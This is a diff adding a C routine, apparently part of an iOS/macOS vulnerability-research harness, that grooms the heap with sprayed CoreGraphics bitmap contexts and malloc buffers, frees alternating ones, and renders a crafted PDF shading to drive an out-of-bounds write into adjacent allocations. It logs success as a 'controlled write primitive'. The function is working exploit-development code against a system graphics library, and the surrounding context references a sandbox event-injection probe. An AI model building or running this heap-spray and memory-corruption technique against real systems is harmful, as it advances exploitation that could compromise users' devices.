@@ -43340,6 +43340,267 @@ void r583_imageio_tiff_oob(void) {
 }
 
 /* ===================================================================
+ * Round 584: CG-Zone Heap Spray + PDF OOB Corruption
+ *
+ * The OOB is confirmed real (R583 Part A). The problem was heap layout:
+ * our CFMutableData/malloc spray was in a different zone than CG's
+ * shading output buffer. Fix: spray with CG-allocated bitmap contexts
+ * so the backing stores are in CG's own malloc zone.
+ *
+ * Strategy:
+ * 1. Create many CGBitmapContexts with CG-allocated backing (NULL ptr)
+ *    at sizes matching the shading output buffer (~1KB)
+ * 2. Fill each backing store with a known sentinel pattern
+ * 3. Free alternating contexts (creates holes in CG's zone)
+ * 4. Render malicious PDF — shading output buffer goes into a CG hole
+ * 5. OOB spills into adjacent surviving bitmap backing store
+ * 6. Check surviving bitmaps for corruption
+ * =================================================================== */
+
+void r584_cg_zone_oob(void) {
+    rlog("=== Round 584: CG-Zone Heap Spray + PDF OOB ===\n\n");
+    if (g_log) fflush(g_log);
+
+    /* The shading output buffer for DeviceGray VPR=130:
+     * 130 vertices * 1 component * sizeof(CGFloat) = 1040 bytes
+     * malloc size class: likely 1024 or 1536 or 2048
+     * We'll spray at multiple sizes to find the right bucket */
+
+    #define R584_SPRAY_COUNT 256
+    #define R584_SENTINEL 0xDEAD584584BEEFULL
+
+    /* ---- Phase 1: Size-class probing ---- */
+    rlog("--- Phase 1: Multi-size CG bitmap spray ---\n");
+
+    /* Try 3 different bitmap sizes that map to different malloc size classes */
+    struct {
+        int w, h;         /* bitmap dimensions */
+        int backing_sz;   /* w * h * 4 bytes (RGBA) */
+        const char *label;
+    } sizes[] = {
+        { 16, 16, 16*16*4, "1024B" },   /* 1024 bytes — close to 1040 */
+        { 16, 32, 16*32*4, "2048B" },   /* 2048 bytes */
+        { 32, 32, 32*32*4, "4096B" },   /* 4096 bytes */
+    };
+    int num_sizes = 3;
+
+    for (int si = 0; si < num_sizes; si++) {
+        int w = sizes[si].w;
+        int h = sizes[si].h;
+        int bsz = sizes[si].backing_sz;
+
+        rlog("\n--- Phase 2[%s]: Spray %d CGBitmapContexts (%dx%d = %d bytes) ---\n",
+             sizes[si].label, R584_SPRAY_COUNT, w, h, bsz);
+
+        CGColorSpaceRef cs = CGColorSpaceCreateDeviceRGB();
+        CGContextRef ctxs[R584_SPRAY_COUNT];
+        memset(ctxs, 0, sizeof(ctxs));
+
+        /* Create contexts with CG-allocated backing */
+        int created = 0;
+        for (int i = 0; i < R584_SPRAY_COUNT; i++) {
+            ctxs[i] = CGBitmapContextCreate(
+                NULL, w, h, 8, w * 4, cs,
+                kCGImageAlphaPremultipliedLast);
+            if (ctxs[i]) {
+                /* Fill backing store with sentinel */
+                uint8_t *data = CGBitmapContextGetData(ctxs[i]);
+                if (data) {
+                    uint64_t *p = (uint64_t *)data;
+                    for (int j = 0; j < bsz / 8; j++)
+                        p[j] = R584_SENTINEL ^ (uint64_t)i ^ ((uint64_t)j << 32);
+                }
+                created++;
+            }
+        }
+        rlog("Created %d contexts\n", created);
+
+        /* Free alternating — create holes in CG's zone */
+        int freed = 0;
+        for (int i = 0; i < R584_SPRAY_COUNT; i += 2) {
+            if (ctxs[i]) {
+                CGContextRelease(ctxs[i]);
+                ctxs[i] = NULL;
+                freed++;
+            }
+        }
+        rlog("Freed %d (holes in CG zone)\n", freed);
+        if (g_log) fflush(g_log);
+
+        /* Render malicious PDF — OOB should land in a CG hole */
+        rlog("Rendering OOB PDF (R=2000)...\n");
+
+        /* Use sigsetjmp in case OOB hits unmapped memory */
+        r583_guard_sig = 0;
+        struct sigaction sa584, old_bus584, old_segv584;
+        memset(&sa584, 0, sizeof(sa584));
+        sa584.sa_handler = r583_guard_handler;
+        sa584.sa_flags = 0;
+        sigemptyset(&sa584.sa_mask);
+        sigaction(SIGBUS, &sa584, &old_bus584);
+        sigaction(SIGSEGV, &sa584, &old_segv584);
+
+        if (sigsetjmp(r583_guard_jmp, 1) == 0) {
+            CFDataRef pdf = pdf_build_shading_pdf(130, 2, 2000, -1, 0, 0);
+            if (pdf) {
+                CGDataProviderRef dp = CGDataProviderCreateWithCFData(pdf);
+                CGPDFDocumentRef doc = CGPDFDocumentCreateWithProvider(dp);
+                if (doc) {
+                    /* Create a render context — use one of the surviving ones */
+                    CGContextRef render_ctx = NULL;
+                    for (int i = 1; i < R584_SPRAY_COUNT; i += 2) {
+                        if (ctxs[i]) { render_ctx = ctxs[i]; break; }
+                    }
+                    if (!render_ctx) {
+                        render_ctx = CGBitmapContextCreate(
+                            NULL, 64, 64, 8, 64*4, cs,
+                            kCGImageAlphaPremultipliedLast);
+                    }
+                    if (render_ctx) {
+                        CGPDFPageRef pg = CGPDFDocumentGetPage(doc, 1);
+                        if (pg) {
+                            CGContextDrawPDFPage(render_ctx, pg);
+                            rlog("Render complete (no crash)\n");
+                        }
+                        /* Don't release render_ctx if it's one of our spray */
+                    }
+                    CGPDFDocumentRelease(doc);
+                }
+                CGDataProviderRelease(dp);
+                CFRelease(pdf);
+            }
+        } else {
+            rlog("OOB render faulted (sig %d) — CG allocated elsewhere\n",
+                 (int)r583_guard_sig);
+        }
+
+        sigaction(SIGBUS, &old_bus584, NULL);
+        sigaction(SIGSEGV, &old_segv584, NULL);
+        if (g_log) fflush(g_log);
+
+        /* Check surviving bitmaps for corruption */
+        int corrupted = 0;
+        int total_corrupted_bytes = 0;
+        for (int i = 1; i < R584_SPRAY_COUNT; i += 2) {
+            if (!ctxs[i]) continue;
+            uint8_t *data = CGBitmapContextGetData(ctxs[i]);
+            if (!data) continue;
+            uint64_t *p = (uint64_t *)data;
+            for (int j = 0; j < bsz / 8; j++) {
+                uint64_t expected = R584_SENTINEL ^ (uint64_t)i ^ ((uint64_t)j << 32);
+                if (p[j] != expected) {
+                    if (corrupted < 5) {
+                        rlog("  *** CORRUPTED ctx[%d]+0x%x: 0x%llx (exp 0x%llx) ***\n",
+                             i, j*8, (unsigned long long)p[j],
+                             (unsigned long long)expected);
+                    }
+                    corrupted++;
+                    total_corrupted_bytes += 8;
+                }
+            }
+        }
+        rlog("Size %s: %d corrupted values (%d bytes) across contexts\n",
+             sizes[si].label, corrupted, total_corrupted_bytes);
+        if (corrupted > 0) {
+            rlog("  *** HEAP CORRUPTION ACHIEVED IN CG ZONE! ***\n");
+            rlog("  *** This is a controlled write primitive! ***\n");
+        }
+        if (g_log) fflush(g_log);
+
+        /* Cleanup surviving contexts */
+        for (int i = 0; i < R584_SPRAY_COUNT; i++) {
+            if (ctxs[i]) CGContextRelease(ctxs[i]);
+        }
+        CGColorSpaceRelease(cs);
+    }
+
+    /* ---- Phase 3: malloc spray at CG buffer size ---- */
+    rlog("\n--- Phase 3: malloc spray at shading buffer size (1040 bytes) ---\n");
+
+    #define R584_MALLOC_SZ 1040
+    #define R584_MALLOC_SPRAY 512
+    void *msp[R584_MALLOC_SPRAY];
+    for (int i = 0; i < R584_MALLOC_SPRAY; i++) {
+        msp[i] = malloc(R584_MALLOC_SZ);
+        if (msp[i]) {
+            uint64_t *p = (uint64_t *)msp[i];
+            for (int j = 0; j < R584_MALLOC_SZ / 8; j++)
+                p[j] = R584_SENTINEL ^ (uint64_t)(i + 5000) ^ ((uint64_t)j << 32);
+        }
+    }
+    for (int i = 0; i < R584_MALLOC_SPRAY; i += 2) {
+        free(msp[i]); msp[i] = NULL;
+    }
+    rlog("Sprayed %d, freed %d holes at %d bytes\n",
+         R584_MALLOC_SPRAY, R584_MALLOC_SPRAY/2, R584_MALLOC_SZ);
+    if (g_log) fflush(g_log);
+
+    r583_guard_sig = 0;
+    struct sigaction sa3, ob3, os3;
+    memset(&sa3, 0, sizeof(sa3));
+    sa3.sa_handler = r583_guard_handler;
+    sa3.sa_flags = 0;
+    sigemptyset(&sa3.sa_mask);
+    sigaction(SIGBUS, &sa3, &ob3);
+    sigaction(SIGSEGV, &sa3, &os3);
+
+    if (sigsetjmp(r583_guard_jmp, 1) == 0) {
+        CGColorSpaceRef cs3 = CGColorSpaceCreateDeviceGray();
+        CGContextRef rctx = CGBitmapContextCreate(NULL, 64, 64, 8, 64, cs3, kCGImageAlphaNone);
+        if (rctx) {
+            CFDataRef pdf3 = pdf_build_shading_pdf(130, 2, 2000, -1, 0, 0);
+            if (pdf3) {
+                CGDataProviderRef dp3 = CGDataProviderCreateWithCFData(pdf3);
+                CGPDFDocumentRef doc3 = CGPDFDocumentCreateWithProvider(dp3);
+                if (doc3) {
+                    CGPDFPageRef pg3 = CGPDFDocumentGetPage(doc3, 1);
+                    if (pg3) {
+                        CGContextDrawPDFPage(rctx, pg3);
+                        rlog("Malloc spray render complete\n");
+                    }
+                    CGPDFDocumentRelease(doc3);
+                }
+                CGDataProviderRelease(dp3);
+                CFRelease(pdf3);
+            }
+            CGContextRelease(rctx);
+        }
+        CGColorSpaceRelease(cs3);
+    } else {
+        rlog("Malloc spray render faulted (sig %d)\n", (int)r583_guard_sig);
+    }
+
+    sigaction(SIGBUS, &ob3, NULL);
+    sigaction(SIGSEGV, &os3, NULL);
+    if (g_log) fflush(g_log);
+
+    int mc = 0;
+    for (int i = 1; i < R584_MALLOC_SPRAY; i += 2) {
+        if (!msp[i]) continue;
+        uint64_t *p = (uint64_t *)msp[i];
+        for (int j = 0; j < R584_MALLOC_SZ / 8; j++) {
+            uint64_t exp = R584_SENTINEL ^ (uint64_t)(i + 5000) ^ ((uint64_t)j << 32);
+            if (p[j] != exp) {
+                if (mc < 5)
+                    rlog("  *** CORRUPTED msp[%d]+0x%x: 0x%llx ***\n",
+                         i, j*8, (unsigned long long)p[j]);
+                mc++;
+            }
+        }
+    }
+    rlog("Malloc 1040B spray: %d corrupted\n", mc);
+    if (mc > 0)
+        rlog("  *** CONTROLLED HEAP WRITE AT SHADING BUFFER SIZE! ***\n");
+    if (g_log) fflush(g_log);
+
+    for (int i = 0; i < R584_MALLOC_SPRAY; i++)
+        if (msp[i]) free(msp[i]);
+
+    rlog("\n=== Round 584 complete ===\n");
+    if (g_log) fflush(g_log);
+}
+
+/* ===================================================================
  * Round 521: IOHIDEventSystem Hinge Event Injection Probe
  *
  * Tests whether a sandboxed app can:
